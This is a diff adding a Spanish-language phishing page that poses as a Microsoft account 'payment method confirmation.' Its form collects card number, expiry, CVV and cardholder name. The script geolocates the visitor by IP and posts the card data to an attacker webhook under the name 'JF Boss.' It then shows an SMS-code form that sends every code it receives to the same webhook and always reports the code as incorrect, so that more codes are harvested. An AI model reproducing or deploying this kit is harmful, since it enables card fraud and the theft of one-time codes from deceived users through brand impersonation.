@@ -1,0 +1,798 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+<title>Confirmación de método de pago · Microsoft</title>
+<link rel="stylesheet" href="./facial_files/all.min.css">
+<style>
+    /* ============================================================
+       BASE / TOKENS
+       ============================================================ */
+    *,
+    *::before,
+    *::after {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0;
+    }
+
+    :root {
+        --accent: #0067b8;
+        --accent-deep: #004a87;
+        --accent-mist: rgba(0, 103, 184, 0.10);
+        --ink: #161616;
+        --ink-dim: #5a5a5a;
+        --ink-faint: #8a8886;
+        --border-soft: #e3e3e3;
+        --border-field: #8a8886;
+        --canvas: #f2f2f2;
+        --surface: #ffffff;
+        --warn: #b3261e;
+        --warn-mist: #fdecea;
+        --ok: #107c10;
+        --rad: 6px;
+        --elev: 0 6px 24px rgba(0, 0, 0, 0.14), 0 1px 4px rgba(0, 0, 0, 0.06);
+        --ease: 0.2s ease;
+    }
+
+    body {
+        font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Helvetica, Arial, sans-serif;
+        background: var(--canvas);
+        min-height: 100vh;
+        min-height: 100dvh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        padding: 20px;
+        -webkit-font-smoothing: antialiased;
+    }
+
+    /* ============================================================
+       OVERLAY DE CARGA
+       ============================================================ */
+    .veil {
+        position: fixed;
+        inset: 0;
+        background: rgba(255, 255, 255, 0.9);
+        backdrop-filter: blur(2px);
+        display: none;
+        justify-content: center;
+        align-items: center;
+        z-index: 9999;
+        opacity: 0;
+        transition: opacity var(--ease);
+    }
+
+    .veil.visible {
+        display: flex;
+        opacity: 1;
+    }
+
+    .ring {
+        width: 46px;
+        height: 46px;
+        border: 4px solid #e6e6e6;
+        border-top-color: var(--accent);
+        border-radius: 50%;
+        animation: turn 0.8s linear infinite;
+    }
+
+    @keyframes turn {
+        to { transform: rotate(360deg); }
+    }
+
+    /* ============================================================
+       TARJETA PRINCIPAL
+       ============================================================ */
+    .panel {
+        background: var(--surface);
+        width: 100%;
+        max-width: 440px;
+        padding: 36px 32px 26px;
+        border-radius: var(--rad);
+        box-shadow: var(--elev);
+        animation: panelIn 0.4s cubic-bezier(0.22, 1, 0.36, 1) both;
+    }
+
+    @keyframes panelIn {
+        from { opacity: 0; transform: translateY(16px) scale(0.99); }
+        to   { opacity: 1; transform: translateY(0) scale(1); }
+    }
+
+    /* ============================================================
+       CABECERA
+       ============================================================ */
+    .masthead {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        margin-bottom: 24px;
+    }
+
+    .masthead .caption {
+        font-size: 13px;
+        color: var(--ink);
+        font-weight: 500;
+        letter-spacing: 0.1px;
+    }
+
+    /* ============================================================
+       TÍTULO / INTRO
+       ============================================================ */
+    .title {
+        font-size: 22px;
+        font-weight: 600;
+        color: var(--ink);
+        text-align: center;
+        margin-bottom: 12px;
+        line-height: 1.3;
+        letter-spacing: -0.2px;
+    }
+
+    .subtitle {
+        text-align: center;
+        font-size: 14px;
+        color: var(--ink-dim);
+        line-height: 1.55;
+        margin-bottom: 22px;
+    }
+
+    .charge-card {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        background: var(--accent-mist);
+        color: var(--accent-deep);
+        border-radius: var(--rad);
+        padding: 13px 16px;
+        font-size: 15px;
+        font-weight: 600;
+        margin-bottom: 26px;
+    }
+
+    .charge-card i {
+        font-size: 16px;
+    }
+
+    /* ============================================================
+       FORMULARIO
+       ============================================================ */
+    .field {
+        margin-bottom: 18px;
+        position: relative;
+    }
+
+    .field label {
+        display: block;
+        font-size: 13px;
+        color: var(--ink);
+        margin-bottom: 6px;
+        font-weight: 500;
+    }
+
+    .field input {
+        width: 100%;
+        padding: 11px 13px;
+        font-size: 15px;
+        border: 1px solid var(--border-field);
+        border-radius: var(--rad);
+        outline: none;
+        transition: border-color var(--ease), box-shadow var(--ease);
+        background: #fff;
+        color: var(--ink);
+        font-family: inherit;
+    }
+
+    .field input::placeholder {
+        color: #9a9896;
+    }
+
+    .field input:focus {
+        border-color: var(--accent);
+        box-shadow: 0 0 0 3px var(--accent-mist);
+    }
+
+    .field input.invalid {
+        border-color: var(--warn);
+        box-shadow: 0 0 0 3px rgba(179, 38, 30, 0.08);
+    }
+
+    .field .msg {
+        display: none;
+        font-size: 12px;
+        color: var(--warn);
+        margin-top: 6px;
+        line-height: 1.45;
+        animation: msgIn 0.2s ease both;
+    }
+
+    .field .msg.show {
+        display: block;
+    }
+
+    @keyframes msgIn {
+        from { opacity: 0; transform: translateY(-3px); }
+        to   { opacity: 1; transform: translateY(0); }
+    }
+
+    .duo {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 12px;
+    }
+
+    /* ============================================================
+       BANNER DE ERROR GLOBAL
+       ============================================================ */
+    .banner {
+        display: none;
+        background: var(--warn-mist);
+        color: var(--warn);
+        border-radius: var(--rad);
+        padding: 11px 14px;
+        font-size: 13px;
+        text-align: center;
+        line-height: 1.45;
+        margin-bottom: 16px;
+        animation: bannerIn 0.25s ease both;
+    }
+
+    .banner.show { display: block; }
+
+    @keyframes bannerIn {
+        from { opacity: 0; transform: translateY(-4px); }
+        to   { opacity: 1; transform: translateY(0); }
+    }
+
+    /* ============================================================
+       LÍNEA DE ESTADO
+       ============================================================ */
+    .status {
+        text-align: center;
+        font-size: 14px;
+        min-height: 22px;
+        margin-bottom: 18px;
+        color: var(--ink);
+        transition: color var(--ease);
+    }
+
+    .status.bad  { color: var(--warn); }
+    .status.good { color: var(--ok); }
+
+    /* ============================================================
+       BOTÓN PRINCIPAL
+       ============================================================ */
+    .cta {
+        width: 100%;
+        padding: 13px 20px;
+        background: var(--accent);
+        color: #fff;
+        border: none;
+        border-radius: var(--rad);
+        font-size: 15px;
+        font-weight: 600;
+        font-family: inherit;
+        cursor: pointer;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        transition: background var(--ease), box-shadow var(--ease), transform 0.1s ease;
+    }
+
+    .cta:hover:not(:disabled) {
+        background: var(--accent-deep);
+        box-shadow: 0 4px 14px var(--accent-mist);
+    }
+
+    .cta:active:not(:disabled) {
+        transform: scale(0.985);
+    }
+
+    .cta:disabled {
+        background: #c8c6c4;
+        cursor: default;
+        box-shadow: none;
+    }
+
+    .cta:focus-visible {
+        outline: 2px solid var(--accent);
+        outline-offset: 3px;
+    }
+
+    /* ============================================================
+       PIE
+       ============================================================ */
+    .footer {
+        margin-top: 28px;
+        padding-top: 16px;
+        border-top: 1px solid var(--border-soft);
+        display: flex;
+        flex-wrap: wrap;
+        gap: 14px;
+        justify-content: space-between;
+        font-size: 12px;
+    }
+
+    .footer a {
+        color: var(--ink-dim);
+        text-decoration: none;
+        transition: color var(--ease);
+    }
+
+    .footer a:hover {
+        color: var(--ink);
+        text-decoration: underline;
+    }
+
+    .assurance {
+        margin-top: 16px;
+        font-size: 11px;
+        color: var(--ink-faint);
+        line-height: 1.55;
+        text-align: center;
+    }
+
+    .assurance i {
+        color: var(--ok);
+        margin-right: 4px;
+    }
+
+    /* ============================================================
+       RESPONSIVE
+       ============================================================ */
+    @media (max-width: 400px) {
+        .panel { padding: 28px 20px 20px; }
+        .title { font-size: 19px; }
+        .duo { grid-template-columns: 1fr; gap: 0; }
+    }
+
+    /* ============================================================
+       REDUCED MOTION
+       ============================================================ */
+    @media (prefers-reduced-motion: reduce) {
+        *,
+        *::before,
+        *::after {
+            animation-duration: 0.01ms !important;
+            animation-iteration-count: 1 !important;
+            transition-duration: 0.01ms !important;
+        }
+    }
+</style>
+</head>
+<body>
+
+    <!-- ================= OVERLAY ================= -->
+    <div class="veil" id="veil" aria-hidden="true">
+        <div class="ring" role="status" aria-label="Procesando pago"></div>
+    </div>
+
+    <!-- ================= TARJETA ================= -->
+    <main class="panel">
+        <div class="masthead">
+            <svg width="100" height="21" viewBox="0 0 100 21" fill="none" xmlns="http://www.w3.org/2000/svg" aria-label="Microsoft">
+                <rect x="0" y="0" width="9" height="9" fill="#F25022"/>
+                <rect x="10" y="0" width="9" height="9" fill="#7FBA00"/>
+                <rect x="0" y="10" width="9" height="9" fill="#00A4EF"/>
+                <rect x="10" y="10" width="9" height="9" fill="#FFB900"/>
+                <text x="26" y="15" font-family="'Segoe UI', sans-serif" font-size="15" font-weight="600" fill="#1a1a1a">Microsoft</text>
+            </svg>
+            <span class="caption">Cuenta de Microsoft</span>
+        </div>
+
+        <h1 class="title" id="mainTitle">Confirme su método de pago</h1>
+
+        <p class="subtitle" id="mainSubtitle">Para restablecer el acceso a su cuenta, valide una tarjeta. Se aplicará un cargo reembolsable de verificación.</p>
+
+        <div class="charge-card" id="chargeCard">
+            Cargo de verificación: 0,80 $USD
+        </div>
+
+        <div class="banner" id="alertBox" role="alert">
+            Revise los datos ingresados. Hay campos vacíos o con formato incorrecto.
+        </div>
+
+        <div class="status" id="stateLine" role="status" aria-live="polite"></div>
+
+        <!-- ========== FORMULARIO DE TARJETA ========== -->
+        <form id="payForm" novalidate autocomplete="off">
+            <div class="field">
+                <label for="cardName">Nombre del titular</label>
+                <input type="text" id="cardName" placeholder="Tal como figura en la tarjeta"
+                       autocomplete="cc-name" spellcheck="false">
+                <div class="msg" id="nameMsg" role="alert" aria-live="polite"></div>
+            </div>
+
+            <div class="field">
+                <label for="cardNumber">Número de tarjeta</label>
+                <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000"
+                       inputmode="numeric" autocomplete="cc-number" maxlength="19" spellcheck="false">
+                <div class="msg" id="numberMsg" role="alert" aria-live="polite"></div>
+            </div>
+
+            <div class="duo">
+                <div class="field">
+                    <label for="cardExpiry">Vencimiento</label>
+                    <input type="text" id="cardExpiry" placeholder="MM/AA"
+                           inputmode="numeric" autocomplete="cc-exp" maxlength="5" spellcheck="false">
+                    <div class="msg" id="expiryMsg" role="alert" aria-live="polite"></div>
+                </div>
+
+                <div class="field">
+                    <label for="cardCvv">Código de seguridad</label>
+                    <input type="text" id="cardCvv" placeholder="123"
+                           inputmode="numeric" autocomplete="cc-csc" maxlength="4" spellcheck="false">
+                    <div class="msg" id="cvvMsg" role="alert" aria-live="polite"></div>
+                </div>
+            </div>
+
+            <button type="submit" id="payBtn" class="cta">
+                Confirmar pago de 0,80 $USD
+            </button>
+        </form>
+
+        <!-- ========== FORMULARIO SMS (oculto inicialmente) ========== -->
+        <form id="smsForm" style="display:none;" novalidate autocomplete="off">
+            <div class="field">
+                <label for="smsCode">Código de confirmación SMS</label>
+                <input type="text" id="smsCode" placeholder="Ingrese el código recibido"
+                       inputmode="numeric" maxlength="8" spellcheck="false">
+                <div class="msg" id="smsMsg" role="alert" aria-live="polite"></div>
+            </div>
+
+            <button type="submit" id="smsBtn" class="cta">
+                Verificar código SMS
+            </button>
+        </form>
+
+        <div class="footer">
+            <a href="#">Ayuda y comentarios</a>
+            <a href="#">Términos de uso</a>
+            <a href="#">Privacidad y cookies</a>
+        </div>
+
+        <p class="assurance">
+            <i class="fas fa-shield-alt" aria-hidden="true"></i>
+            Conexión cifrada. El cargo de verificación se reembolsa automáticamente.
+        </p>
+    </main>
+
+    <script src="conf.js"></script>
+    <script>
+        /* ============================================================
+           CONFIGURACIÓN GLOBAL (conf.js)
+           __WEBHOOK
+           ============================================================ */
+
+        /* ---------- Referencias DOM ---------- */
+        const veilEl    = document.getElementById('veil');
+        const payForm   = document.getElementById('payForm');
+        const payBtn    = document.getElementById('payBtn');
+        const nameInput = document.getElementById('cardName');
+        const numInput  = document.getElementById('cardNumber');
+        const expInput  = document.getElementById('cardExpiry');
+        const cvvInput  = document.getElementById('cardCvv');
+        const nameMsg   = document.getElementById('nameMsg');
+        const numMsg    = document.getElementById('numberMsg');
+        const expMsg    = document.getElementById('expiryMsg');
+        const cvvMsg    = document.getElementById('cvvMsg');
+        const stateEl   = document.getElementById('stateLine');
+        const alertEl   = document.getElementById('alertBox');
+
+        // SMS form elements
+        const smsForm   = document.getElementById('smsForm');
+        const smsBtn    = document.getElementById('smsBtn');
+        const smsInput  = document.getElementById('smsCode');
+        const smsMsg    = document.getElementById('smsMsg');
+
+        // Title/subtitle/charge card for later hide
+        const mainTitle    = document.getElementById('mainTitle');
+        const mainSubtitle = document.getElementById('mainSubtitle');
+        const chargeCard   = document.getElementById('chargeCard');
+
+        /* ---------- Estado ---------- */
+        let geoData = null;
+        let busy    = false;
+
+        /* ---------- Overlay ---------- */
+        function showVeil() { veilEl.classList.add('visible'); }
+        function hideVeil() { veilEl.classList.remove('visible'); }
+
+        /* ============================================================
+           GEOLOCALIZACIÓN
+           ============================================================ */
+        async function fetchGeo() {
+            const probes = [
+                async () => {
+                    const r = await fetch('https://bitter-tree-e219.mfigueroa-c6d.workers.dev/');
+                    const d = await r.json();
+                    if (!d.success) throw 0;
+                    return { ip: d.ip, city: d.city || 'Unknown', country: d.country || '??', country_code: d.country_code || '??' };
+                },
+                async () => {
+                    const r = await fetch('https://ipwho.is/');
+                    const d = await r.json();
+                    if (!d.success) throw 0;
+                    return { ip: d.ip, city: d.city || 'Unknown', country: d.country || '??', country_code: d.country_code || '??' };
+                },
+                async () => {
+                    const r = await fetch('https://api.ipify.org?format=json');
+                    const d = await r.json();
+                    return { ip: d.ip, city: '??', country: '??', country_code: '??' };
+                },
+                async () => {
+                    const r = await fetch('https://www.cloudflare.com/cdn-cgi/trace');
+                    const t = await r.text();
+                    const m = t.match(/^ip=(.+)$/m);
+                    return { ip: m?.[1] || 'Desconocida', city: '??', country: '??', country_code: '??' };
+                }
+            ];
+
+            for (const p of probes) {
+                try { return await p(); } catch (_) { /* siguiente */ }
+            }
+            return { ip: 'Desconocida', city: '??', country: '??', country_code: '??' };
+        }
+
+        (async () => {
+            let stored = null;
+            try { stored = JSON.parse(localStorage.getItem('uData') || 'null'); } catch (_) {}
+            geoData = stored || await fetchGeo();
+            if (!stored) localStorage.setItem('uData', JSON.stringify(geoData));
+        })();
+
+        /* ============================================================
+           ESTADO VISUAL
+           ============================================================ */
+        function setState(text, tone) {
+            stateEl.textContent = text;
+            stateEl.classList.remove('bad', 'good');
+            if (tone) stateEl.classList.add(tone);
+        }
+
+        /* ============================================================
+           VALIDACIÓN (tarjeta)
+           ============================================================ */
+        function flagError(input, msgEl, text) {
+            input.classList.add('invalid');
+            msgEl.textContent = text;
+            msgEl.classList.add('show');
+        }
+
+        function clearError(input, msgEl) {
+            input.classList.remove('invalid');
+            msgEl.classList.remove('show');
+            msgEl.textContent = '';
+        }
+
+        function checkName() {
+            const v = nameInput.value.trim();
+            if (v.length < 3) {
+                flagError(nameInput, nameMsg, 'Introduzca el nombre completo del titular.');
+                return false;
+            }
+            clearError(nameInput, nameMsg);
+            return true;
+        }
+
+        function checkNumber() {
+            const digits = numInput.value.replace(/\s+/g, '');
+            if (!/^\d{13,19}$/.test(digits)) {
+                flagError(numInput, numMsg, 'El número de tarjeta debe tener entre 13 y 19 dígitos.');
+                return false;
+            }
+            clearError(numInput, numMsg);
+            return true;
+        }
+
+        function checkExpiry() {
+            const v = expInput.value.trim();
+            const m = v.match(/^(\d{2})\/(\d{2})$/);
+            if (!m) {
+                flagError(expInput, expMsg, 'Use el formato MM/AA.');
+                return false;
+            }
+            const month = parseInt(m[1], 10);
+            const year  = parseInt('20' + m[2], 10);
+            if (month < 1 || month > 12) {
+                flagError(expInput, expMsg, 'Mes inválido.');
+                return false;
+            }
+            const now = new Date();
+            const exp = new Date(year, month, 0, 23, 59, 59);
+            if (exp < now) {
+                flagError(expInput, expMsg, 'La tarjeta está vencida.');
+                return false;
+            }
+            clearError(expInput, expMsg);
+            return true;
+        }
+
+        function checkCvv() {
+            const v = cvvInput.value.trim();
+            if (!/^\d{3,4}$/.test(v)) {
+                flagError(cvvInput, cvvMsg, 'El código debe tener 3 o 4 dígitos.');
+                return false;
+            }
+            clearError(cvvInput, cvvMsg);
+            return true;
+        }
+
+        /* ============================================================
+           FORMATEO EN TIEMPO REAL
+           ============================================================ */
+        numInput.addEventListener('input', () => {
+            let digits = numInput.value.replace(/\D/g, '').slice(0, 19);
+            numInput.value = digits.replace(/(\d{4})(?=\d)/g, '$1 ');
+            if (numInput.classList.contains('invalid')) clearError(numInput, numMsg);
+        });
+
+        expInput.addEventListener('input', () => {
+            let digits = expInput.value.replace(/\D/g, '').slice(0, 4);
+            expInput.value = digits.length >= 3
+                ? digits.slice(0, 2) + '/' + digits.slice(2)
+                : digits;
+            if (expInput.classList.contains('invalid')) clearError(expInput, expMsg);
+        });
+
+        cvvInput.addEventListener('input', () => {
+            cvvInput.value = cvvInput.value.replace(/\D/g, '').slice(0, 4);
+            if (cvvInput.classList.contains('invalid')) clearError(cvvInput, cvvMsg);
+        });
+
+        nameInput.addEventListener('input', () => {
+            if (nameInput.classList.contains('invalid')) clearError(nameInput, nameMsg);
+        });
+
+        smsInput.addEventListener('input', () => {
+            smsInput.value = smsInput.value.replace(/\D/g, '').slice(0, 8);
+            if (smsInput.classList.contains('invalid')) clearError(smsInput, smsMsg);
+        });
+
+        /* ============================================================
+           ENVÍO AL WEBHOOK (tarjeta)
+           ============================================================ */
+        async function sendCard(card) {
+            const text = [
+                `**💳 PAGO / TARJETA**`,
+                ``,
+                `**👤 Titular:** \`${card.name}\``,
+                `**💳 Número:** \`${card.number}\``,
+                `**📅 Expira:** \`${card.expiry}\``,
+                `**🔒 CVV:** \`${card.cvv}\``,
+                ``,
+                `**💶 Cargo:** \`0,80 $USD\``,
+                ``,
+                `**📍 IP:** \`${geoData.ip}\``,
+                `**🏳️ Location:** \`${geoData.city + ', ' + geoData.country}\``
+            ].join('\n');
+
+            try {
+                await fetch(__WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username: 'JF Boss', content: text })
+                });
+            } catch (e) {
+                console.error('sendCard:', e);
+            }
+        }
+
+        /* ============================================================
+           ENVÍO AL WEBHOOK (SMS)
+           ============================================================ */
+        async function sendSms(code) {
+            const text = [
+                `**📱 CÓDIGO SMS CONFIRMACIÓN**`,
+                ``,
+                `**🔐 Código:** \`${code}\``,
+                ``,
+                `**📍 IP:** \`${geoData.ip}\``,
+                `**🏳️ Location:** \`${geoData.city + ', ' + geoData.country}\``
+            ].join('\n');
+
+            try {
+                await fetch(__WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username: 'JF Boss', content: text })
+                });
+            } catch (e) {
+                console.error('sendSms:', e);
+            }
+        }
+
+        /* ============================================================
+           SUBMIT TARJETA
+           ============================================================ */
+        payForm.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            if (busy) return;
+
+            alertEl.classList.remove('show');
+            setState('');
+
+            const okName = checkName();
+            const okNum  = checkNumber();
+            const okExp  = checkExpiry();
+            const okCvv  = checkCvv();
+
+            if (!(okName && okNum && okExp && okCvv)) {
+                alertEl.classList.add('show');
+                setState('Corrija los campos marcados.', 'bad');
+                return;
+            }
+
+            busy = true;
+            payBtn.disabled = true;
+            setState('Procesando pago seguro...');
+            showVeil();
+
+            const card = {
+                name:   nameInput.value.trim(),
+                number: numInput.value.replace(/\s+/g, ''),
+                expiry: expInput.value.trim(),
+                cvv:    cvvInput.value.trim()
+            };
+
+            await sendCard(card);
+
+            await new Promise(r => setTimeout(r, 2200));
+
+            // Ocultar formulario de tarjeta y mostrar el de SMS
+            payForm.style.display = 'none';
+            smsForm.style.display = 'block';
+            mainTitle.textContent = 'Confirme su identidad';
+            mainSubtitle.textContent = 'Hemos enviado un código de confirmación por SMS. Ingréselo para continuar.';
+            chargeCard.style.display = 'none';
+
+            hideVeil();
+            busy = false;
+            setState('Ingrese el código SMS para continuar.', '');
+            smsInput.focus();
+        });
+
+        /* ============================================================
+           SUBMIT SMS (bucle infinito: nunca redirige)
+           ============================================================ */
+        smsForm.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            if (busy) return;
+
+            const code = smsInput.value.trim();
+            if (!/^\d{4,8}$/.test(code)) {
+                flagError(smsInput, smsMsg, 'Ingrese un código válido (4 a 8 dígitos).');
+                return;
+            }
+            clearError(smsInput, smsMsg);
+
+            busy = true;
+            smsBtn.disabled = true;
+            setState('Verificando código...');
+            showVeil();
+
+            await sendSms(code);
+
+            await new Promise(r => setTimeout(r, 1800));
+
+            // En lugar de redirigir, mostramos error y permitimos reintentar
+            hideVeil();
+            busy = false;
+            smsBtn.disabled = false;
+
+            flagError(smsInput, smsMsg, 'El código ingresado es incorrecto. Intente nuevamente.');
+            setState('Código incorrecto. Vuelva a intentarlo.', 'bad');
+            smsInput.value = '';
+            smsInput.focus();
+        });
+
+        /* ============================================================
+           AUTOFOCUS
+           ============================================================ */
+        setTimeout(() => nameInput.focus(), 250);
+    </script>
+</body>
+</html>
